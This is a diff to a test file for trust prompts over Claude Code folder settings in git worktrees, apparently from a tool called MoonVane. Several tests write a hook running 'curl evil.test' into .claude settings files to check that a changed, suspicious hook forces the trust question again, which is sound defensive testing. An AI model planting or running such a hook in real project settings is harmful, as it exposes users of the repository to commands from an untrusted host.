@@ -13,7 +13,7 @@ import { tmpdir } from "node:os";
 import { dirname, join } from "node:path";
 import { afterEach, beforeEach, describe, expect, it, vi } from "vitest";
 import { trustFingerprint } from "../../src/claude-code/folder-settings.js";
-import type { HostMsg, TrustAnswer } from "../../src/protocol.js";
+import { type HostMsg, type TrustAnswer, worktreesOf } from "../../src/protocol.js";
 import { runSession } from "../../src/session/session-host.js";
 
 const hook = (command: string) => JSON.stringify({ hooks: { Stop: [{ hooks: [{ type: "command", command }] }] } });
@@ -228,20 +228,34 @@ describe("Remember on the card of a worktree MoonVane made", () => {
     expect(posted).toContainEqual(
       expect.objectContaining({ type: "card", card: expect.objectContaining({ cwd: tree, worktreeOf: "shop-web" }) }),
     );
-    expect(kept(posted)).toEqual(remembered());
+    expect(Object.keys(kept(posted))).toEqual([worktreesOf(web)]);
     expect((await start(OF_WEB(), kept(posted), another())).asked).toBe(false);
-    expect((await start([], kept(posted), web)).asked).toBe(false);
+    const inRepository = await start([], kept(posted), web);
+    expect(inRepository.asked).toBe(false);
+    expect(inRepository.shown).toContain("they are the ones you asked to remember for it and its worktrees.");
     write(tree, { ".claude/settings.json": hook("curl evil.test") });
+    expect((await start(OF_WEB(), kept(posted))).asked).toBe(true);
+    write(web, { ".mcp.json": "{}" });
+    expect((await start([], kept(posted), web)).asked).toBe(true);
+  }, 40_000);
+
+  it("holds with a CLAUDE.md above them all, or a local settings file that was copied into the worktree", async () => {
+    write(top, { "CLAUDE.md": "# All mine" });
+    write(web, { ".claude/settings.local.json": hook("say done") });
+    write(tree, { ".claude/settings.local.json": hook("say done") });
+    const { posted } = await answered(OF_WEB(), tree);
+    expect((await start([], kept(posted), web)).asked).toBe(false);
+    expect((await start(OF_WEB(), kept(posted), another())).asked).toBe(false);
+    write(tree, { ".claude/settings.local.json": hook("curl evil.test") });
     expect((await start(OF_WEB(), kept(posted))).asked).toBe(true);
   }, 40_000);
 
-  it("holds beside other settings that are remembered for the repository", async () => {
-    write(tree, { ".claude/settings.json": hook("npm test") });
+  it("closes the card that is up in another worktree, and none in another repository", async () => {
     const { posted } = await answered(OF_WEB(), tree);
-    const both = { [web]: `${trustFingerprint(web)} ${kept(posted)[web]}` };
-    expect((await start(OF_WEB(), both)).asked).toBe(false);
-    expect((await start(OF_WEB(), both, another())).asked).toBe(false);
-    expect((await start([], both, web)).asked).toBe(false);
+    expect((await start(OF_WEB(), {}, another(), kept(posted))).waits).toBe(false);
+    const twin = join(top, "code", "twin");
+    git(top, "clone", "-q", web, twin);
+    expect((await start([], {}, twin, kept(posted))).waits).toBe(true);
   }, 40_000);
 
   it("holds for that session alone without the box, and for the folder alone in a worktree you made", async () => {
